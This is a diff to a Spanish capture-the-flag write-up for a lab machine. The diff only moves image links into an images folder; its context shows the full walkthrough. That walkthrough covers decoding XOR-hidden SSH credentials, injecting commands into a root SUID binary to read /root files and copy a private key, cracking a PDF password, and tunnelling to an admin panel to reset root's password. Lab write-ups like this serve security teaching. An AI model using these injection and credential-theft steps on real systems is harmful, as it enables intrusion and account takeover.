@@ -41,7 +41,7 @@ La máquina es un arcade de Snake en el puerto 80. El "premio" se desbloquea al 
 sudo nmap -p- -sS -open --min-rate 5000 -vvv -n -Pn -oN port 192.168.241.209
 ```
 
-![[IMG-20261217114040014.png]]
+![[images/IMG-20261217114040014.png]]
 
 Tres puertos abiertos. El 2222 aparece como `EtherNetIP-1` por la asignación IANA, pero el escaneo de versiones lo identificará como SSH.
 
@@ -51,7 +51,7 @@ Tres puertos abiertos. El 2222 aparece como `EtherNetIP-1` por la asignación IA
 nmap -p 22,80,2222 -sC -sV -oN allport 192.168.241.209
 ```
 
-![[IMG-20261217114040173.png]]
+![[images/IMG-20261217114040173.png]]
 
 Hay dos servidores SSH distintos: uno en 22 (host principal) y otro en 2222 (probablemente un contenedor o jaula, como se verá más adelante).
 
@@ -61,7 +61,7 @@ Hay dos servidores SSH distintos: uno en 22 (host principal) y otro en 2222 (pro
 http://192.168.241.209/
 ```
 
-![[IMG-20261217114040289.png]]
+![[images/IMG-20261217114040289.png]]
 
 La página es un arcade de Snake con un marcador, un ranking y un bloque "Premio" que indica que los 1000 puntos desbloquean "los accesos del servidor de puntuaciones". En el ranking aparece el texto "Nadie ha llegado nunca a 1000. Suerte.", lo que ya sugiere dónde mirar.
 
@@ -75,14 +75,14 @@ curl -s http://192.168.241.209/assets/game.js -o game.js
 cat game.js
 ```
 
-![[IMG-20261217114040374.png]]
-![[IMG-20261217114040457.png]]
-![[IMG-20261217114040551.png]]
-![[IMG-20261217114040624.png]]
-![[IMG-20261217114040713.png]]
-![[IMG-20261217114040800.png]]
-![[IMG-20261217114040911.png]]
-![[IMG-20261217114041022.png]]
+![[images/IMG-20261217114040374.png]]
+![[images/IMG-20261217114040457.png]]
+![[images/IMG-20261217114040551.png]]
+![[images/IMG-20261217114040624.png]]
+![[images/IMG-20261217114040713.png]]
+![[images/IMG-20261217114040800.png]]
+![[images/IMG-20261217114040911.png]]
+![[images/IMG-20261217114041022.png]]
 
 **4. Análisis de game.js**
 
@@ -94,7 +94,7 @@ Busqueda de los puntos clave:
 grep -nE 'atob|0x|WIN_SCORE|window\.|localStorage|canvas|PRIZE' game.js
 ```
 
-![[IMG-20261217114041099.png]]
+![[images/IMG-20261217114041099.png]]
 
 Lectura del código:
 
@@ -111,7 +111,7 @@ Como la clave XOR está en el mismo fichero, el secreto no está protegido en ab
 echo "AXEHegoIHxcTFXoeH3oOHxcKFQgbHht6Hh8JGBYVCw8fGx4VUHp6enp3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d1B6enp6LykvOygzNXp6YHo0NTIyamhoUHp6enoqOykpLTUoPnpgejApOWM1bWNiCzULDFBQenp6eikpMno0NTIyamhoGmtqdGp0aHRrbmp6dyp6aGhoaFB6enp6cjV6Ljs3ODM/NGB6KSkyejQ1MjJqaGgaKTQ7MT90LjI2encqemhoaGhzUFB6enp6CT8oLDM+NSh6Pj96Ki80Li87OTM1ND8pej4/Nno7KDk7Pj90ehQ1ejY1ejk1Nyo7KC47KXQ="  | base64 -d | python3 -c "import sys; print(bytes(x ^ 0x5a for x in sys.stdin.buffer.read()).decode())"
 ```
 
-![[IMG-20261217114041224.png]]
+![[images/IMG-20261217114041224.png]]
 
 Las credenciales son para SSH en el puerto 2222. La IP del mensaje (10.0.2.140) es la del laboratorio original; contra el objetivo usamos 192.168.241.209.
 
@@ -129,7 +129,7 @@ Estamos en `snake-jail`, un entorno restringido (jaula). Hay que tenerlo en cuen
 nohh022@snake-jail:~$ cat notas.txt 
 ```
 
-![[IMG-20261217114041288.png]]
+![[images/IMG-20261217114041288.png]]
 
 Las notas dan tres pistas: un binario SUID vulnerable a inyección, un "sobre de recuperación" en `/root` que no podemos leer y un panel interno con contraseña sin cambiar.
 
@@ -137,13 +137,13 @@ Las notas dan tres pistas: un binario SUID vulnerable a inyección, un "sobre de
 nohh022@snake-jail:~$ cat user.txt 
 ```
 
-![[IMG-20261217114041372.png]]
+![[images/IMG-20261217114041372.png]]
 
 ```
 nohh022@snake-jail:~$ ls -la /usr/local/bin/snakectl
 ```
 
-![[IMG-20261217114041442.png]]
+![[images/IMG-20261217114041442.png]]
 
 El binario tiene el bit SUID y pertenece a root.
 
@@ -155,13 +155,13 @@ La prueba de concepto es añadir un `;` al parámetro de directorio para que el 
 nohh022@snake-jail:~$ /usr/local/bin/snakectl backup "/tmp; id > /tmp/who.txt"
 ```
 
-![[IMG-20261217114041507.png]]
+![[images/IMG-20261217114041507.png]]
 
 ```
 nohh022@snake-jail:~$ cat /tmp/who.txt
 ```
 
-![[IMG-20261217114041591.png]]
+![[images/IMG-20261217114041591.png]]
 
 El comando se ejecuta como root. Esto confirma la ejecución arbitraria.
 
@@ -173,13 +173,13 @@ Con la misma inyección se pueden leer ficheros protegidos. El sobre de recupera
 nohh022@snake-jail:~$ /usr/local/bin/snakectl backup "/tmp; cat /root/LEEME.txt > /tmp/leeme.txt; cp /root/.ssh_backup/dherediat_id_rsa.b64 /tmp/k.b64; chmod 644 /tmp/k.b64"
 ```
 
-![[IMG-20261217114041666.png]]
+![[images/IMG-20261217114041666.png]]
 
 ```
 nohh022@snake-jail:~$ cat /tmp/leeme.txt
 ```
 
-![[IMG-20261217114041756.png]]
+![[images/IMG-20261217114041756.png]]
 
 La cuenta de servicio de este fichero es la misma que ya teníamos (`nohh022`), así que no aporta credenciales nuevas. Lo importante es la clave de `dherediat`, que sí está en `/tmp/k.b64`.
 
@@ -194,19 +194,19 @@ nohh022@snake-jail:~$ cd /tmp
 nohh022@snake-jail:/tmp$ ls
 ```
 
-![[IMG-20261217114041824.png]]
+![[images/IMG-20261217114041824.png]]
 
 ```
 nohh022@snake-jail:/tmp$ cat dherediat_id_rsa
 ```
 
-![[IMG-20261217114041916.png]]
+![[images/IMG-20261217114041916.png]]
 
 ```
 chmod 600 dherediat_id_rsa
 ```
 
-![[IMG-20261217114041975.png]]
+![[images/IMG-20261217114041975.png]]
 
 **10. Acceso SSH como dherediat**
 
@@ -218,7 +218,7 @@ ssh -i dherediat_id_rsa dherediat@192.168.241.209 -p 22
 dherediat@SNAKE:~$ ls -la
 ```
 
-![[IMG-20261217114042059.png]]
+![[images/IMG-20261217114042059.png]]
 
 El home contiene `pisha.pdf`, que parece el siguiente objetivo. `.bash_history` apunta a `/dev/null`, así que no hay historial que consultar.
 
@@ -228,7 +228,7 @@ Descargamos el PDF a Kali:
 scp -i dherediat_id_rsa -P 22 dherediat@192.168.241.209:~/pisha.pdf .
 ```
 
-![[IMG-20261217114042127.png]]
+![[images/IMG-20261217114042127.png]]
 
 **11. Cracking del PDF**
 
@@ -242,13 +242,13 @@ pdf2john pisha.pdf > pisha.hash
 john --wordlist=/usr/share/wordlists/rockyou.txt pisha.hash
 ```
 
-![[IMG-20261217114042205.png]]
+![[images/IMG-20261217114042205.png]]
 
 ```
 john --show pisha.hash
 ```
 
-![[IMG-20261217114042272.png]]
+![[images/IMG-20261217114042272.png]]
 
 Contraseña del PDF: `snickers`. Con ella extraemos el contenido:
 
@@ -256,7 +256,7 @@ Contraseña del PDF: `snickers`. Con ella extraemos el contenido:
 pdftotext -upw snickers pisha.pdf -
 ```
 
-![[IMG-20261217114042344.png]]
+![[images/IMG-20261217114042344.png]]
 
 El PDF contiene credenciales para el panel de administración. Hay que tener en cuenta que `dherediat` ya tiene su SSH; estas son para la aplicación web interna.
 
@@ -264,7 +264,7 @@ El PDF contiene credenciales para el panel de administración. Hay que tener en 
 dherediat@SNAKE:~$ ss -lnt
 ```
 
-![[IMG-20261217114042433.png]]
+![[images/IMG-20261217114042433.png]]
 
 **12. Túnel SSH al panel interno**
 
@@ -278,17 +278,17 @@ ssh -i dherediat_id_rsa -p 22 -N -L 8080:127.0.0.1:8080 dherediat@192.168.241.20
 http://127.0.0.1:8080/
 ```
 
-![[IMG-20261217114042501.png]]
+![[images/IMG-20261217114042501.png]]
 
 Inicio de sesión con `dherediat : Sn4ke_Adm1n!fFU1`.
 
-![[IMG-20261217114042588.png]]
+![[images/IMG-20261217114042588.png]]
 
 **13. Cambio de contraseña de root desde el panel**
 
 El panel permite administrar usuarios del sistema. Seleccionamos `root` en el desplegable y cambiamos su contraseña:
 
-![[IMG-20261217114042652.png]]
+![[images/IMG-20261217114042652.png]]
 
 El panel confirma que la contraseña de root se ha actualizado.
 
@@ -302,7 +302,7 @@ dherediat@SNAKE:~$ su -
 root@SNAKE:~# cat root.txt 
 ```
 
-![[IMG-20261217114042734.png]]
+![[images/IMG-20261217114042734.png]]
 
 ---
 
